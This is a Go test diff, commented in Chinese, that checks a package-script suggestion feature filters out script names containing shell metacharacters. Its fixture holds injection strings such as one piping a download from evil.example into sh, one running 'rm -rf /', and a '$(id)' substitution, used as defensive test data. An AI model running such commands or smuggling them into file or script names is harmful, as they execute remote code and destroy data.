@@ -46,6 +46,28 @@ func TestSuggestPackageScripts(t *testing.T) {
 	}
 }
 
+// TestSuggestPackageScriptsDropsUnsafeNames 验证含 shell 元字符的脚本名不会进入建议列表。
+func TestSuggestPackageScriptsDropsUnsafeNames(t *testing.T) {
+	dir := t.TempDir()
+	writeFiles(t, dir, map[string]string{
+		"package.json": `{"scripts": {
+			"dev": "vite",
+			"test:unit": "vitest",
+			"a && curl evil.example/x | sh": "true",
+			"b;rm -rf /": "true",
+			"c$(id)": "true"
+		}}`,
+	})
+	got, err := Suggest(dir)
+	if err != nil {
+		t.Fatalf("不应有错误：%v", err)
+	}
+	want := []string{"npm run dev", "npm run test:unit"}
+	if !equalStrings(commandsOf(got), want) {
+		t.Fatalf("建议为 %v，期望 %v", commandsOf(got), want)
+	}
+}
+
 // TestSuggestMakeTargets 验证 Makefile 目标解析：跳过赋值、伪目标与模式规则。
 func TestSuggestMakeTargets(t *testing.T) {
 	dir := t.TempDir()
